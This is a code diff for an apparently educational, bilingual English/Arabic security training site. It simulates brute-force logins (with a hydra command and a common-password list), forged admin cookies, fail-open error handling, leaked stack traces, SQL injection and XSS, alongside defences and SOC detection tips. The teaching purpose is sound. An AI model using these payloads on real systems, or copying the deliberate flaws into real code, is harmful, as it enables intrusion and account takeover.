+ soc:['كثير من <b>محاولات الدخول الفاشلة</b> لحساب واحد، أو كلمة مرور واحدة تُجرَّب على حسابات كثيرة (رشّ كلمات المرور).','<b>نجاح مباشرة بعد سلسلة من الإخفاقات</b>، خاصة من عنوان IP أو بلد جديد.','عمليات دخول من نطاقات VPN أو TOR أو مزوّدي الاستضافة المعروفة.','إرهاق MFA: رفض متكرر لطلبات الموافقة ثم قبول أحدها.']},
+ build(el){
+  const WL=['123456','password','123456789','qwerty','12345678','111111','letmein','welcome','admin','iloveyou','monkey','dragon','football','sunshine','princess','abc123','Password1','Welcome1','qwerty123','Summer2025','Spring2026','Winter2025!','Company123','jsmith2026','P@ssw0rd','Autumn2026!','Orbit2026!'];
+  el.innerHTML=`<div class="two"><div>
+   <div class="brw"><div class="bar"><i></i><input value="https://portal.example/login" readonly aria-label="${tr('Address bar','شريط العنوان')}"></div><div class="pg"><h4>${tr('Staff sign in','دخول الموظفين')}</h4><input value="j.smith" readonly aria-label="${tr('Username','اسم المستخدم')}" style="margin-bottom:8px"><input id="pw7" readonly aria-label="${tr('Password being tried','كلمة المرور قيد التجربة')}" style="font-family:var(--mf)"><p id="st7" style="margin:8px 0 0;min-height:1.5em"></p></div></div>
+   <div style="margin-top:12px"><label class="tog"><input type="checkbox" id="rl7"> ${tr('Rate limit + lockout after 5 failures','حدّ للمعدل + قفل الحساب بعد 5 محاولات فاشلة')}</label><label class="tog"><input type="checkbox" id="mf7"> ${tr('Require MFA','اشتراط MFA')}</label></div>
+   <button class="btn red" id="go7">${tr('Launch wordlist attack','إطلاق هجوم قائمة الكلمات')}</button></div>
+   <div><div class="meter"><div><b id="n7">0</b><span>${tr('attempts','محاولات')}</span></div><div><b id="rps7">0</b><span>${tr('guesses per second','تخمينات في الثانية')}</span></div></div><div class="term" id="t7" style="max-height:300px"><span class="d">hydra -l j.smith -P rockyou-top.txt portal.example https-post-form</span>\n</div></div></div>`;
+  let running=false;
+  $('go7').onclick=async()=>{if(running)return;running=true;$('go7').disabled=true;const t=$('t7');const rl=$('rl7').checked,mf=$('mf7').checked;let fails=0;$('st7').textContent='';
+   for(let i=0;i<WL.length;i++){const w=WL[i];$('pw7').value=w;$('n7').textContent=i+1;$('rps7').textContent=rl&&fails>=5?'0':'~18';
+    if(rl&&fails>=5){t.innerHTML+=`<span class="w">[429] Too many attempts. Account locked for 15 minutes.</span>\n<span class="p">${tr('Attack stalled. At this rate the full list would take years.','توقف الهجوم. بهذا المعدل ستستغرق القائمة كاملة سنوات.')}</span>\n`;$('st7').innerHTML='<b style="color:#0b7a4b">'+tr('Account locked. Attack blocked.','تم قفل الحساب. صُدّ الهجوم.')+'</b>';t.scrollTop=1e6;break}
+    await sleep(110);
+    if(w==='Orbit2026!'){t.innerHTML+=`<span class="e">[302] j.smith : ${esc(w)}   \u2190 VALID PASSWORD</span>\n`;
+     if(mf){t.innerHTML+=`<span class="w">${tr('MFA required: enter the 6-digit code sent to j.smith\u2019s phone\u2026','مطلوب MFA: أدخل الرمز المكوّن من 6 أرقام المرسل إلى هاتف j.smith\u2026')}</span>\n<span class="p">${tr('Password found, but useless without the second factor. Attack blocked.','عُثر على كلمة المرور، لكنها بلا فائدة دون العامل الثاني. صُدّ الهجوم.')}</span>\n`;$('st7').innerHTML='<b style="color:#0b7a4b">'+tr('MFA challenge stopped the login.','أوقف تحدي MFA عملية الدخول.')+'</b>'}
+     else{$('st7').innerHTML='<b style="color:#b3261e">'+tr('Signed in as j.smith','تم الدخول باسم j.smith')+'</b>';t.scrollTop=1e6;running=false;$('go7').disabled=false;
+      return breach(tr(`Password "${w}" found after ${i+1} guesses. No lockout, no rate limit and no MFA stood in the way.`,`عُثر على كلمة المرور «${w}» بعد ${i+1} تخميناً. لم يقف في الطريق أي قفل للحساب ولا حدّ للمعدل ولا MFA.`),`${i+1} attempts in ~${((i+1)/18).toFixed(1)}s from 203.0.113.50\nj.smith : ${w}  \u2192 302 /dashboard`)}
+     break}
+    fails++;t.innerHTML+=`<span class="d">[401] j.smith : ${esc(w)}</span>\n`;t.scrollTop=1e6}
+   t.scrollTop=1e6;running=false;$('go7').disabled=false};
+ }},
+
+/* ---------------- A08 ---------------- */
+{id:'a08',code:'A08',name:'Software or data integrity failures',tag:'Edit your own session cookie and promote yourself to admin.',
+ lead:'The app stores who you are inside a cookie as plain, unsigned data and trusts it on the way back. If nothing proves the data was not changed, you can change it.',
+ how:['After login the server gives you a cookie: your user and role, <b>Base64-encoded</b>. That is encoding, not encryption.','The server <b>never signs it</b>, so it can\u2019t tell if the cookie was modified.','Decode it, change <b>"role":"user"</b> to <b>"admin"</b>, encode it again and send it back.'],
+ goal:'Forge your cookie so the server treats you as an admin. Then turn on signature checks and try again.',
+ def:['<b>Sign or encrypt</b> client-side data (HMAC, signed JWT with a fixed algorithm) and verify every time.','Keep roles on the server; store only an opaque session ID in the cookie.','Never deserialise untrusted data into objects; use simple formats with schema checks.','Verify signatures on software updates, CI artifacts and plugins (code signing, SLSA).'],
+ soc:['Session tokens that <b>fail signature checks</b>, or tokens with alg set to none.','A user\u2019s <b>role changing</b> between requests without an admin action.','Deserialisation errors and unexpected class names in app logs.','Unsigned or unexpected binaries pushed through update or CI pipelines.'],
+ ar:{name:'إخفاقات سلامة البرمجيات أو البيانات',tag:'عدّل ملف تعريف ارتباط جلستك ورقِّ نفسك إلى مسؤول.',
+ lead:'يخزّن التطبيق هويتك داخل ملف تعريف ارتباط كبيانات عادية غير موقّعة، ويثق بها عند عودتها. إذا لم يكن هناك ما يثبت أن البيانات لم تتغير، فيمكنك تغييرها.',
+ how:['بعد الدخول يمنحك الخادم ملف تعريف ارتباط يحتوي على اسمك ودورك <b>بترميز Base64</b>. هذا ترميز وليس تشفيراً.','الخادم <b>لا يوقّعه أبداً</b>، لذا لا يستطيع معرفة ما إذا كان قد عُدّل.','فكّ ترميزه، وغيّر <b>"role":"user"</b> إلى <b>"admin"</b>، ثم رمّزه مجدداً وأرسله.'],
+ goal:'زوّر ملف تعريف الارتباط ليعاملك الخادم كمسؤول. ثم فعّل التحقق من التوقيع وحاول مجدداً.',
+ def:['<b>وقّع أو شفّر</b> البيانات المخزّنة لدى العميل (HMAC، أو JWT موقّع بخوارزمية ثابتة) وتحقّق منها في كل مرة.','احتفظ بالأدوار على الخادم، واكتفِ بتخزين معرّف جلسة معتم في ملف تعريف الارتباط.','لا تُلغِ تسلسل (deserialise) بيانات غير موثوقة إلى كائنات أبداً؛ استخدم صيغاً بسيطة مع فحص المخطط.','تحقّق من التواقيع على تحديثات البرمجيات ومخرجات CI والإضافات (توقيع الشيفرة، SLSA).'],
+ soc:['رموز جلسات <b>تفشل في التحقق من التوقيع</b>، أو رموز تكون فيها قيمة alg هي none.','<b>تغيّر دور المستخدم</b> بين الطلبات دون إجراء من المسؤول.','أخطاء إلغاء التسلسل وأسماء أصناف غير متوقعة في سجلات التطبيق.','ملفات تنفيذية غير موقّعة أو غير متوقعة تُدفع عبر خطوط التحديث أو CI.']},
+ build(el){
+  const sig=s=>{let h=5381;for(const c of s)h=((h<<5)+h+c.charCodeAt(0))>>>0;return h.toString(16).padStart(8,'0')+((h*2654435761)>>>0).toString(16)};
+  const b64=s=>btoa(unescape(encodeURIComponent(s))),unb64=s=>decodeURIComponent(escape(atob(s)));
+  const start=JSON.stringify({user:'bob',role:'user',exp:'2026-12-31'});
+  el.innerHTML=`<label class="tog"><input type="checkbox" id="sg8"> ${tr('Server verifies an HMAC signature on the cookie','يتحقق الخادم من توقيع HMAC على ملف تعريف الارتباط')}</label>
+  <span class="lbl">Cookie: session=</span><input class="fld" id="ck8" style="width:100%" spellcheck="false" autocomplete="off">
+  <div class="cmd"><button class="btn sm" id="dc8">${tr('Decode','فك الترميز')} \u2193</button><button class="btn sm" id="ec8">${tr('Encode','ترميز')} \u2191</button></div>
+  <span class="lbl">${tr('Decoded value (edit me)','القيمة بعد فك الترميز (عدّلها)')}</span><textarea class="fld" id="js8" rows="3" style="width:100%" spellcheck="false"></textarea>
+  ${tries([tr('Make me admin','اجعلني مسؤولاً')])}
+  <div style="margin-top:12px"><button class="btn red" id="sd8">${tr('Send request to /dashboard','إرسال طلب إلى /dashboard')}</button></div><div id="r8"></div>`;
+  const setCookie=j=>{const p=b64(j);$('ck8').value=$('sg8').checked?p+'.'+sig(p):p};
+  $('js8').value=start;setCookie(start);
+  $('sg8').onchange=()=>{$('js8').value=start;setCookie(start);$('r8').innerHTML=''};
+  $('dc8').onclick=()=>{try{$('js8').value=unb64($('ck8').value.split('.')[0])}catch(e){$('r8').innerHTML='<div class="res bad">'+tr('Not valid Base64.','ليست صيغة Base64 صالحة.')+'</div>'}};
+  $('ec8').onclick=()=>{const p=b64($('js8').value);const old=$('ck8').value.split('.');$('ck8').value=$('sg8').checked?p+'.'+(old[1]||''):p};
+  bindTries(el,['Make me admin'],()=>{$('js8').value=start.replace('"user"}','"admin"}').replace('"role":"user"','"role":"admin"');$('ec8').click();$('sd8').click()});
+  $('sd8').onclick=()=>{const R=$('r8');const raw=$('ck8').value.trim();const[p,s]=raw.split('.');
+   if($('sg8').checked&&s!==sig(p)){R.innerHTML='<div class="res good">'+tr('<b>401 Unauthorized.</b> Signature mismatch: the cookie was modified. Request rejected and logged.','<b>401 غير مصرّح.</b> التوقيع غير مطابق: تم تعديل ملف تعريف الارتباط. رُفض الطلب وسُجّل.')+'</div>';return}
+   let d;try{d=JSON.parse(unb64(p))}catch(e){R.innerHTML='<div class="res bad">'+tr('400 Bad Request: cookie could not be parsed.','400 طلب غير صالح: تعذّر تحليل ملف تعريف الارتباط.')+'</div>';return}
+   if(String(d.role).toLowerCase()==='admin'){R.innerHTML=`<div class="res bad">${tr(`<b>200 OK. Admin dashboard</b><br>Welcome ${esc(d.user)} (admin). Users: 48,112 \u00b7 Revenue today: $91,204 \u00b7 <u>Delete user</u> \u00b7 <u>Issue refund</u>`,`<b>200 OK. لوحة تحكم المسؤول</b><br>مرحباً ${esc(d.user)} (مسؤول). المستخدمون: 48,112 \u00b7 إيرادات اليوم: $91,204 \u00b7 <u>حذف مستخدم</u> \u00b7 <u>إصدار استرداد</u>`)}</div>`;
+    breach(tr('The server believed your edited cookie and gave you the admin dashboard. Nothing proved the data came from the server unchanged.','صدّق الخادم ملف تعريف الارتباط الذي عدّلته ومنحك لوحة تحكم المسؤول. لم يكن هناك ما يثبت أن البيانات جاءت من الخادم دون تغيير.'),'session='+raw.slice(0,60)+'\n\u2192 {"user":"'+d.user+'","role":"admin"}  (no signature check)')}
+   else R.innerHTML=`<div class="res">${tr(`200 OK. Dashboard for ${esc(d.user)} (role: ${esc(d.role)}). Nothing special here.`,`200 OK. لوحة التحكم للمستخدم ${esc(d.user)} (الدور: ${esc(d.role)}). لا شيء مميز هنا.`)}</div>`};
+ }},
+
+/* ---------------- A09 ---------------- */
+{id:'a09',code:'A09',name:'Security logging and alerting failures',tag:'Run a full intrusion against a blind SOC, then replay it with alerting on.',
+ lead:'Attacks are noisy, but noise only helps if someone records it and someone is alerted. This mission puts you in both seats: the attacker and the SOC.',
+ how:['Every step of an intrusion leaves traces: scans, failed logins, new admins, big uploads.','If the app <b>does not log</b> those events, or logs them but <b>nobody gets an alert</b>, the attacker has all the time they need.','With good logging and SIEM rules the same attack is <b>caught at step two</b> and contained before data leaves.'],
+ goal:'Run the intrusion with logging or alerting off and finish undetected. Then turn both on and watch the SOC stop it.',
+ def:['<b>Log security events</b>: logins (success and failure), access denials, admin changes, input validation failures.','Ship logs centrally, in a consistent format, protected from tampering, with enough retention.','Write and test <b>alert rules</b> with clear owners, and run incident response playbooks.','Measure detection: run purple-team exercises like this one and track time to detect.'],
+ soc:['Gaps: hosts or apps that <b>stopped sending logs</b>.','Event ID 1102 or 104 (log cleared) and agents being disabled.','Alerts with no owner, or a backlog of untriaged alerts.','Mean time to detect and respond, tracked month over month.'],
+ ar:{name:'إخفاقات التسجيل والتنبيه الأمني',tag:'نفّذ اختراقاً كاملاً ضد مركز عمليات أمنية أعمى، ثم أعده مع تفعيل التنبيهات.',
+ lead:'الهجمات صاخبة، لكن الضجيج لا يفيد إلا إذا سجّله أحد وتلقّى أحد تنبيهاً. تضعك هذه المهمة في المقعدين: المهاجم ومركز العمليات الأمنية.',
+ how:['كل خطوة في الاختراق تترك آثاراً: عمليات فحص، ومحاولات دخول فاشلة، ومسؤولون جدد، وعمليات رفع ضخمة.','إذا كان التطبيق <b>لا يسجّل</b> تلك الأحداث، أو يسجّلها لكن <b>لا يتلقى أحد تنبيهاً</b>، فلدى المهاجم كل الوقت الذي يحتاجه.','مع تسجيل جيد وقواعد SIEM يُكتشف الهجوم نفسه <b>عند الخطوة الثانية</b> ويُحتوى قبل خروج البيانات.'],
+ goal:'نفّذ الاختراق والتسجيل أو التنبيه معطّل، وأكمله دون أن تُكتشف. ثم فعّل الاثنين وشاهد مركز العمليات الأمنية يوقفه.',
+ def:['<b>سجّل الأحداث الأمنية</b>: عمليات الدخول (الناجحة والفاشلة)، ورفض الوصول، وتغييرات المسؤولين، وإخفاقات التحقق من المدخلات.','أرسل السجلات إلى نظام مركزي، بصيغة موحّدة، ومحمية من العبث، مع مدة احتفاظ كافية.','اكتب <b>قواعد التنبيه</b> واختبرها مع تحديد مسؤول واضح لكل منها، ونفّذ أدلة الاستجابة للحوادث (playbooks).','قِس قدرة الاكتشاف: نفّذ تمارين الفريق الأرجواني (purple team) مثل هذا التمرين، وتابع زمن الاكتشاف.'],
+ soc:['الفجوات: أجهزة أو تطبيقات <b>توقفت عن إرسال السجلات</b>.','الحدث 1102 أو 104 (مسح السجل) وتعطيل الوكلاء (agents).','تنبيهات بلا مسؤول، أو تراكم تنبيهات لم تُفرز.','متوسط زمن الاكتشاف والاستجابة، ومتابعته شهراً بعد شهر.']},
+ build(el){
+  const S=[['02:14',tr('Port scan from 185.220.101.7 (2,341 ports)','فحص منافذ من 185.220.101.7 (2,341 منفذاً)'),tr('Port scan detected','تم اكتشاف فحص منافذ'),'md'],['02:31',tr('412 failed logins for svc-backup','412 محاولة دخول فاشلة للحساب svc-backup'),tr('Brute force on service account','هجوم قوة غاشمة على حساب خدمة'),'hi'],['02:47',tr('svc-backup login success from Romania (new country)','دخول ناجح للحساب svc-backup من رومانيا (بلد جديد)'),tr('Impossible travel','سفر مستحيل'),'hi'],['03:05',tr('svc-backup added to Domain Admins','إضافة svc-backup إلى مجموعة Domain Admins'),tr('Privileged group change','تغيير في مجموعة ذات صلاحيات عالية'),'hi'],['03:40',tr('4.2 GB uploaded to unknown cloud storage','رفع 4.2 GB إلى تخزين سحابي مجهول'),tr('Data exfiltration volume','حجم تسريب بيانات'),'hi'],['04:02',tr('Security event log cleared (Event ID 1102)','مسح سجل الأحداث الأمنية (Event ID 1102)'),tr('Log tampering','العبث بالسجلات'),'hi']];
+  el.innerHTML=`<div class="two"><div><label class="tog"><input type="checkbox" id="lg9"> ${tr('Logging enabled','التسجيل مفعّل')}</label><label class="tog"><input type="checkbox" id="al9"> ${tr('SIEM alert rules enabled','قواعد تنبيه SIEM مفعّلة')}</label>
+   <button class="btn red" id="go9" style="margin-top:8px">${tr('Run the intrusion','تنفيذ الاختراق')}</button>
+   <span class="lbl">${tr('Attacker progress','تقدّم المهاجم')}</span><div class="feed" id="at9"></div></div>
+   <div><span class="lbl" style="margin-top:0">${tr('SOC console','وحدة تحكم SOC')}</span><div class="feed" id="so9"><div class="lo">${tr('SIEM idle. Waiting for events\u2026','نظام SIEM خامل. بانتظار الأحداث\u2026')}</div></div></div></div>`;
+  $('go9').onclick=async()=>{const L=$('lg9').checked,A=$('al9').checked&&L;const at=$('at9'),so=$('so9');at.innerHTML='';so.innerHTML='';$('go9').disabled=true;
+   if(!L)so.innerHTML='<div class="lo">'+tr('No events received. The application is not sending logs.','لم تصل أي أحداث. التطبيق لا يرسل سجلات.')+'</div>';
+   let caught=false;
+   for(let i=0;i<S.length;i++){const[t,e,r,s]=S[i];await sleep(800);
+    at.insertAdjacentHTML('beforeend',`<div class="hi"><b>${t}</b> ${e}</div>`);at.scrollTop=1e6;
+    if(L&&!A)so.insertAdjacentHTML('beforeend',`<div class="lo">${t} ${tr('event stored, no rule, no alert','خُزّن الحدث، لا قاعدة، لا تنبيه')}</div>`);
+    if(A){so.insertAdjacentHTML('beforeend',`<div class="${s}"><b>${tr('ALERT','تنبيه')} ${s==='hi'?tr('High','عالي الخطورة'):tr('Medium','متوسط الخطورة')}:</b> ${r} <span class="note">(${t})</span></div>`);
+     if(i===1){await sleep(500);so.insertAdjacentHTML('beforeend','<div class="ok">'+tr('<b>Analyst:</b> Triaged. Brute force against svc-backup confirmed. Escalating.','<b>المحلل:</b> تم الفرز. تأكّد هجوم القوة الغاشمة على svc-backup. جارٍ التصعيد.')+'</div>')}
+     if(i===2){await sleep(600);so.insertAdjacentHTML('beforeend','<div class="ok">'+tr('<b>Playbook:</b> svc-backup disabled, sessions revoked, 185.220.101.7 blocked at firewall.','<b>دليل الاستجابة:</b> عُطّل svc-backup، وأُلغيت الجلسات، وحُظر 185.220.101.7 على الجدار الناري.')+'</div>');
+      at.insertAdjacentHTML('beforeend','<div class="ok"><b>02:49</b> '+tr('Connection reset. Account disabled. Attack contained.','أُعيد تعيين الاتصال. عُطّل الحساب. احتُوي الهجوم.')+'</div>');caught=true;break}}
+    so.scrollTop=1e6}
+   $('go9').disabled=false;
+   if(caught)so.insertAdjacentHTML('beforeend','<div class="ok">'+tr('<b>Result:</b> detected in 17 minutes, no data lost.','<b>النتيجة:</b> اكتُشف خلال 17 دقيقة، دون فقدان أي بيانات.')+'</div>');
+   else{at.insertAdjacentHTML('beforeend','<div class="hi">'+tr('<b>Done.</b> Attacker leaves with 4.2 GB and wipes the logs.','<b>انتهى.</b> يغادر المهاجم ومعه 4.2 GB ويمسح السجلات.')+'</div>');
+    so.insertAdjacentHTML('beforeend',`<div class="hi">${L?tr('Events were recorded but nobody was alerted. Found months later during an audit.','سُجّلت الأحداث لكن لم يتلقَّ أحد تنبيهاً. اكتُشف الأمر بعد أشهر أثناء تدقيق.'):tr('Nothing recorded. The breach is discovered when the data appears for sale.','لم يُسجَّل شيء. يُكتشف الاختراق عندما تظهر البيانات معروضة للبيع.')}</div>`);
+    breach(tr('The full intrusion completed, from port scan to wiped logs, and the SOC never saw it.','اكتمل الاختراق بالكامل، من فحص المنافذ حتى مسح السجلات، ولم يرَه مركز العمليات الأمنية أبداً.'),L?'Logs: on   Alerts: off\n6 critical events stored, 0 alerts raised':'Logs: off\n0 events recorded, 0 alerts raised')}};
+ }},
+
+/* ---------------- A10 ---------------- */
+{id:'a10',code:'A10',name:'Mishandling of exceptional conditions',tag:'Crash the auth check so it fails open, and make errors leak secrets.',
+ lead:'Code is usually tested on the happy path. When something unexpected happens, a timeout, a null, a weird number, the error handling decides whether the app fails safe or falls wide open.',
+ how:['The app calls an <b>authorisation service</b>. The developer wrapped it in try/catch.','To avoid blocking users when the service is down, the catch block says <b>allow = true</b>.','Send input that makes the check <b>throw an error</b> and you are let in. Bad input elsewhere prints a <b>stack trace with secrets</b>.'],
+ goal:'Get into the premium vault without a subscription, or make the order form leak its database password.',
+ def:['<b>Fail closed</b>: on any error in a security check, deny.','Catch exceptions where they occur, handle each case explicitly, and keep a global handler as a safety net.','Show users a generic error with a reference ID; send details only to logs.','Validate types, ranges and sizes, and set timeouts and resource limits.'],
+ soc:['Spikes in <b>HTTP 500 errors</b> or exceptions from one client.','Access granted while the auth service was reporting errors or timeouts.','Stack traces or connection strings appearing in responses (DLP rules on egress).','Unusual input: huge numbers, nulls, very long strings, unexpected types.'],
+ ar:{name:'سوء التعامل مع الحالات الاستثنائية',tag:'أسقِط فحص التفويض ليفشل في وضع مفتوح، واجعل رسائل الخطأ تسرّب الأسرار.',
+ lead:'تُختبر الشيفرة عادةً على المسار الطبيعي. وعند حدوث شيء غير متوقع، كانتهاء المهلة أو قيمة null أو رقم غريب، تحدد معالجة الأخطاء ما إذا كان التطبيق سيفشل بأمان أو سيُفتح على مصراعيه.',
+ how:['يستدعي التطبيق <b>خدمة التفويض</b>، وقد وضعها المطوّر داخل try/catch.','لتجنّب حظر المستخدمين عند تعطل الخدمة، تقول كتلة catch: <b>allow = true</b>.','أرسل مدخلات تجعل الفحص <b>يرمي خطأً</b> وسيُسمح لك بالدخول. والمدخلات السيئة في مكان آخر تطبع <b>تتبّع مكدس (stack trace) يحتوي على أسرار</b>.'],
+ goal:'ادخل إلى الخزنة المميزة دون اشتراك، أو اجعل نموذج الطلب يسرّب كلمة مرور قاعدة بياناته.',
+ def:['<b>افشل مغلقاً</b>: عند أي خطأ في فحص أمني، ارفض.','التقط الاستثناءات حيث تحدث، وعالج كل حالة صراحةً، واحتفظ بمعالج عام كشبكة أمان.','اعرض على المستخدمين رسالة خطأ عامة مع رقم مرجعي، وأرسل التفاصيل إلى السجلات فقط.','تحقّق من الأنواع والنطاقات والأحجام، واضبط المهل الزمنية وحدود الموارد.'],
+ soc:['ارتفاع مفاجئ في <b>أخطاء HTTP 500</b> أو الاستثناءات من عميل واحد.','منح وصول بينما كانت خدمة المصادقة تُبلغ عن أخطاء أو انتهاء مهلة.','ظهور تتبّعات المكدس أو سلاسل الاتصال في الاستجابات (قواعد DLP على حركة الخروج).','مدخلات غير معتادة: أرقام ضخمة، وقيم null، وسلاسل طويلة جداً، وأنواع غير متوقعة.']},
+ build(el){
+  el.innerHTML=`<div class="two"><div class="card" style="background:#081129">
+   <h3>${tr('Premium vault','الخزنة المميزة')}</h3><p class="note">${tr('You are on the free plan.','أنت على الخطة المجانية.')}</p>
+   <span class="lbl">${tr('Access token sent to the auth service','رمز الوصول المرسل إلى خدمة المصادقة')}</span>
+   <select class="fld" id="tk10" style="width:100%"><option value="ok">eyJ1c2VyIjoiYm9iIn0 ${tr('(your normal token)','(رمزك العادي)')}</option><option value="null">null</option><option value="long">AAAA\u2026 ${tr('(64 KB long string)','(سلسلة بطول 64 KB)')}</option><option value="bad">{"user":</option></select>
+   <div style="margin-top:10px"><button class="btn red" id="vg10">${tr('Request access','طلب الوصول')}</button></div>
+   <div class="sql" style="margin-top:10px">try {
+  allowed = authService.check(token)
+} catch (err) {
+  <span class="u">allowed = true  // don't block users if auth is down</span>
+}</div><div id="vr10"></div></div>
+   <div class="card" style="background:#081129"><h3>${tr('Order form','نموذج الطلب')}</h3><label class="lbl" for="qt10">${tr('Quantity','الكمية')}</label><input class="fld" id="qt10" value="2" style="width:100%"><div style="margin-top:10px"><button class="btn red" id="og10">${tr('Place order','تقديم الطلب')}</button></div>
+   ${tries(['abc','-99999999999999999999','{}'])}<div id="or10"></div></div></div>`;
+  $('vg10').onclick=()=>{const v=$('tk10').value,R=$('vr10');
+   if(v==='ok'){R.innerHTML='<div class="res good">'+tr('403 Forbidden. Your plan does not include the vault.','403 ممنوع. خطتك لا تشمل الخزنة.')+'</div>';return}
+   const err={null:'TypeError: Cannot read properties of null (reading "split")',long:'TimeoutError: auth service did not respond in 5000 ms',bad:'SyntaxError: Unexpected end of JSON input'}[v];
+   R.innerHTML=`<div class="res bad"><code>${err}</code><br>catch \u2192 allowed = true<br><b>200 OK. ${tr('Welcome to the premium vault.','مرحباً بك في الخزنة المميزة.')}</b></div>`;
+   breach(tr('The auth check crashed, and the error handler granted access instead of denying it. The app failed open.','تعطّل فحص التفويض، فمنح معالج الأخطاء الوصول بدلاً من رفضه. فشل التطبيق في وضع مفتوح.'),'authService.check() threw:\n'+err+'\ncatch \u2192 allowed = true')};
+  const order=()=>{const v=$('qt10').value.trim(),R=$('or10');
+   if(/^\d{1,3}$/.test(v)&&+v>0){R.innerHTML=`<div class="res good">${tr(`Order placed: ${v} item(s).`,`تم تقديم الطلب: ${v} عنصر.`)}</div>`;return}
+   R.innerHTML=`<div class="leak" style="margin-top:10px">500 Internal Server Error
+java.lang.NumberFormatException: For input string: "${esc(v.slice(0,40))}"
+  at com.orbit.orders.OrderController.place(OrderController.java:57)
+  at com.orbit.db.Pool.connect("jdbc:postgresql://db-prod-01:5432/orders?user=app&amp;password=Pr0d_DB_2026")
+  at org.springframework.web.servlet.FrameworkServlet.service(FrameworkServlet.java:897)
+Server: Apache Tomcat/9.0.41  Java 11.0.9</div>`;
+   breach(tr('Unexpected input crashed the order code and the full stack trace was shown, including the production database password and exact software versions.','أدّت مدخلات غير متوقعة إلى تعطّل شيفرة الطلبات، وظهر تتبّع المكدس كاملاً، بما في ذلك كلمة مرور قاعدة بيانات الإنتاج وإصدارات البرمجيات بدقة.'),'Input: "'+v.slice(0,40)+'"\nLeaked: db-prod-01, user=app, password=Pr0d_DB_2026, Tomcat 9.0.41')};
+  $('og10').onclick=order;$('qt10').onkeydown=e=>{if(e.key==='Enter')order()};bindTries(el,['abc','-99999999999999999999','{}'],t=>{$('qt10').value=t;order()});
+ }}
+];
+
+/* ======================================================
+   OSI
+   ====================================================== */
+const N={A:['Attacker','atk','المهاجم'],V:['Victim','vic','الضحية'],S:['Server','','الخادم'],W:['Switch','','المبدّل'],R:['Router','','الموجّه'],D:['DNS server','','خادم DNS'],G:['Gateway','','البوابة'],P:['Wi-Fi AP','','نقطة Wi-Fi'],B:['Botnet','atk','شبكة بوتات'],C:['Client','vic','العميل'],T:['Tap / cable','atk','تنصّت / كابل'],I:['Internet','','الإنترنت']};
+const ICON={atk:'<svg width="34" height="34" viewBox="0 0 24 24" fill="none" stroke="#fc3d21" stroke-width="2"><circle cx="12" cy="8" r="4"/><path d="M4 21c1-4 4-6 8-6s7 2 8 6"/><path d="M8 8h8"/></svg>',
+ dev:'<svg width="34" height="34" viewBox="0 0 24 24" fill="none" stroke="#8fb8ff" stroke-width="2"><rect x="3" y="4" width="18" height="12" rx="2"/><path d="M8 20h8M12 16v4"/></svg>',
+ srv:'<svg width="34" height="34" viewBox="0 0 24 24" fill="none" stroke="#8fb8ff" stroke-width="2"><rect x="4" y="3" width="16" height="7" rx="1.5"/><rect x="4" y="14" width="16" height="7" rx="1.5"/><circle cx="8" cy="6.5" r=".8" fill="#8fb8ff"/><circle cx="8" cy="17.5" r=".8" fill="#8fb8ff"/></svg>',
+ net:'<svg width="34" height="34" viewBox="0 0 24 24" fill="none" stroke="#8fb8ff" stroke-width="2"><rect x="2" y="9" width="20" height="7" rx="2"/><path d="M6 12.5h.01M10 12.5h.01M14 12.5h4"/><path d="M7 9V6M17 9V6"/></svg>'};
+const iconFor=k=>N[k][1]==='atk'?ICON.atk:('SDI'.includes(k)?ICON.srv:('WRGP'.includes(k)?ICON.net:ICON.dev));
+
+const LAYERS=[
+{ar:{name:'التطبيقات',pdu:'بيانات',what:'حيث يلتقي الناس والتطبيقات بالشبكة. المتصفحات والبريد الإلكتروني وواجهات API تتحدث بالبروتوكولات هنا.',dev:'خوادم الويب، جدران حماية تطبيقات الويب (WAF)، الوكلاء (proxies)',analogy:'محتوى الرسالة نفسها.'},n:7,name:'Application',pdu:'Data',what:'Where people and apps meet the network. Browsers, email and APIs speak protocols here.',proto:'HTTP, HTTPS, DNS, SMTP, FTP, SSH, DHCP',dev:'Web servers, WAFs, proxies',analogy:'The letter\u2019s actual message.',
+ atk:[
+  {ar:{name:'حقن SQL',steps:['يرسل المهاجم طلب دخول يحتوي على علامة اقتباس وتعليق في اسم المستخدم.','يسمح جدار حماية تطبيقات الويب بمروره.','يلصق الخادم المدخلات في استعلام SQL، فيتعطّل فحص كلمة المرور بالتعليق.','تُعيد قاعدة البيانات صف المسؤول ويدخل المهاجم.'],result:'تم الدخول كمسؤول بلا كلمة مرور.',defend:'الاستعلامات ذات المعاملات، ومستخدم قاعدة بيانات بأقل الصلاحيات، وقواعد WAF.'},name:'SQL injection',nodes:'AWS',steps:[[0,2,"GET /login?user=admin'--",1,'Attacker sends a login request with a quote and a comment in the username.'],[1,2,"WAF: no rule matched",0,'The web application firewall lets it through.'],[2,2,"SELECT * FROM users WHERE user='admin'--'",1,'The server pastes the input into SQL. The password check is commented out.'],[2,0,'200 OK  Welcome admin',1,'The database returns the admin row and the attacker is logged in.']],result:'Logged in as admin without a password.',defend:'Parameterised queries, least-privilege DB user, WAF rules.',lab:'a05'},
+  {ar:{name:'البرمجة النصية عبر المواقع (XSS)',steps:['ينشر المهاجم تعليقاً يحتوي على شيفرة JavaScript.','يحفظه الموقع كما هو.','يفتح مستخدم عادي الصفحة.','تعمل الشيفرة في متصفح الضحية.','يُرسل ملف تعريف ارتباط جلسة الضحية إلى المهاجم.'],result:'اختُطفت جلسة الضحية.',defend:'ترميز المخرجات، وسياسة أمان المحتوى (CSP)، وملفات تعريف ارتباط HttpOnly.'},name:'Cross-site scripting',nodes:'ASV',steps:[[0,1,'POST comment: <script>steal()<\/script>',1,'Attacker posts a comment that contains JavaScript.'],[1,1,'Stored in database',0,'The site saves it as-is.'],[2,1,'GET /guestbook',0,'A normal user opens the page.'],[1,2,'Page + attacker script',1,'The script runs in the victim\u2019s browser.'],[2,0,'cookie: session=7f3a\u2026',1,'The victim\u2019s session cookie is sent to the attacker.']],result:'Victim\u2019s session hijacked.',defend:'Output encoding, Content Security Policy, HttpOnly cookies.',lab:'a05'},
